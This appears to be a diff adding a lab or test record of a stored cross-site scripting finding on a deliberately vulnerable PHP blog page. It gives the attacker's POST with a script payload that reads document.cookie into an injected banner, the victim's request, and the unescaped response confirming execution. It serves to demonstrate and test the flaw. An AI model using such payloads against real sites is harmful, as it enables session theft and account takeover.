@@ -1,0 +1,18 @@
+V5: Stored XSS (blog), xss_stored_1.php
+
+REQUEST
+POST /xss_stored_1.php  (attacker session)
+entry=<script>document.body.insertAdjacentHTML('afterbegin','<div style=background:#b00020;color:#fff;font:bold 18px monospace;padding:12px>V5 executed on '+location.host+' | document.cookie = '+document.cookie+'</div>')</script>&blog=submit&entry_add=
+
+GET /xss_stored_1.php  (victim session)
+
+RESPONSE
+HTTP 200
+X-Powered-By: PHP/5.5.9-1ubuntu4.14
+Content-Type: text/html
+
+RESPONSE EXCERPT
+<td><script>document.body.insertAdjacentHTML('afterbegin','<div style=background:#b00020;color:#fff;font:bold 18px monospace;padding:12px>V5 executed on '+location.host+' | document.cookie = '+document.cookie+'</div>')</script></td>
+
+BROWSER
+banner injected: True
